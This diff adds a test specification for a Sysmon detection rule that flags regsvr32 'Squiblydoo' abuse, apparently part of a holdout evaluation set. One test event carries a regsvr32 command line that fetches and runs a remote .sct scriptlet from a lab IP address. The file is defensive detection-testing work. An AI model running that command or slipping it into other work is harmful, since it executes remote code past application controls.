@@ -1,0 +1,24 @@
+rule_id: 100505
+name: Regsvr32 abuse
+technique: T1218.010
+tactic: Defense Evasion
+platform: windows
+split: holdout
+log_source: Microsoft-Windows-Sysmon/Operational (EID 1)
+attack_script: attacks/windows/T1218.010-regsvr32-abuse.ps1
+rule_file: rules/defense_evasion.xml
+status: drafted
+
+test_cases:
+  - name: regsvr32 Squiblydoo remote sct
+    expect_match: true
+    expect_rule_id: 100505
+    expect_level: 10
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\regsvr32.exe'
+      win.eventdata.commandLine: 'regsvr32.exe /s /n /u /i:http://192.168.56.99/file.sct scrobj.dll'
+  - name: regsvr32 normal DLL registration (benign)
+    expect_match: false
+    event_fields:
+      win.eventdata.image: 'C:\Windows\System32\regsvr32.exe'
+      win.eventdata.commandLine: 'regsvr32.exe /s C:\Windows\System32\wshom.ocx'
